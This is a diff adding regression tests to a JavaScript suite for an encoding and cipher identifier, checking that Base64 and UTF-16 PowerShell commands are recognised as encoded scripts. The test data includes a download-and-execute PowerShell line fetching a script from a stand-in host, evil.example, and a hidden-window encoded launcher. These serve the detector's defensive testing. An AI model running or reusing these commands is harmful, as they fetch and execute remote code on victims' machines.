@@ -201,5 +201,38 @@ ok('temperature is in a sane range', MODEL.T >= 0.5 && MODEL.T <= 3);
   ok('report uses plain hyphens only', !/[–—]/.test(rep));
 }
 
+
+// ---- PowerShell and UTF-16 text behind Base64 (regression: these were called "Homophonic substitution")
+{
+  const b64u16 = (t) => Buffer.from(t, 'utf16le').toString('base64');
+  const SCRIPT = 'IEX (New-Object Net.WebClient).DownloadString("http://evil.example/a.ps1")';
+  const CMD = 'powershell -nop -w hidden -enc ' + b64u16(SCRIPT);
+  let r = await identify(CMD);
+  let top = r.hypotheses[0] || {};
+  ok('PowerShell -enc command line: top is the decode chain', top.head === 'layers' && /PowerShell EncodedCommand/.test(top.label) && /PowerShell script/.test(top.label), JSON.stringify(r.hypotheses.slice(0, 3).map(h => [h.p, h.label])));
+  ok('PowerShell -enc: suggests powershell_encodedcommand_decode', JSON.stringify(top.next || []).includes('powershell_encodedcommand_decode'));
+  ok('PowerShell -enc: no classical cipher hypothesis', !r.hypotheses.some(h => h.head === 'classical'), JSON.stringify(r.hypotheses.map(h => h.label)));
+  ok('PowerShell -enc: preview shows the script', r.layers && r.layers.final.preview.includes('DownloadString'));
+  for (const flag of ['-e', '-EncodedCommand', '/enc', '-ec']) {
+    r = await identify('pwsh.exe -NoProfile ' + flag + ' ' + b64u16('Start-Process calc.exe'));
+    ok('flag ' + flag + ' recognised', r.hypotheses[0] && /PowerShell EncodedCommand/.test(r.hypotheses[0].label), JSON.stringify((r.hypotheses[0] || {}).label));
+  }
+  r = await identify(b64u16(SCRIPT));
+  top = r.hypotheses[0] || {};
+  ok('bare Base64 of UTF-16LE script: Base64 chain on top', top.head === 'layers' && /^Base64 > PowerShell script/.test(top.label), JSON.stringify(r.hypotheses.slice(0, 3).map(h => [h.p, h.label])));
+  ok('bare Base64 of UTF-16LE script: no classical hypothesis', !r.hypotheses.some(h => h.head === 'classical'));
+  r = await identify(Buffer.from(SCRIPT).toString('base64'));
+  ok('bare Base64 of UTF-8 script: Base64 chain on top', (r.hypotheses[0] || {}).head === 'layers' && /PowerShell script/.test(r.hypotheses[0].label), JSON.stringify(r.hypotheses.slice(0, 3).map(h => [h.p, h.label])));
+  r = await identify(b64u16('The quick brown fox jumps over the lazy dog and then sleeps in the sun.'));
+  ok('Base64 of UTF-16LE English text decodes to text', (r.hypotheses[0] || {}).head === 'layers' && /^Base64 > text/.test(r.hypotheses[0].label), JSON.stringify(r.hypotheses.slice(0, 2).map(h => [h.p, h.label])));
+  // a Base64 token that decodes to nothing readable is still an encoding, never a classical cipher
+  const rnd = Buffer.from(Array.from({ length: 48 }, (_, i) => (i * 197 + 91) % 256)).toString('base64');
+  r = await identify(rnd);
+  ok('opaque Base64 token: not a classical cipher', !r.hypotheses.some(h => h.head === 'classical') && r.hypotheses.length > 0, JSON.stringify(r.hypotheses.map(h => [h.head, h.label])));
+  // real classical ciphertext is still classified as before
+  r = await identify(caesar(EN.slice(0, 400), 7));
+  ok('Caesar text still classical', (r.hypotheses[0] || {}).head === 'classical', JSON.stringify((r.hypotheses[0] || {}).label));
+}
+
 console.log(`\nidentify: ${pass} passed, ${fail} failed`);
 process.exit(fail ? 1 : 0);
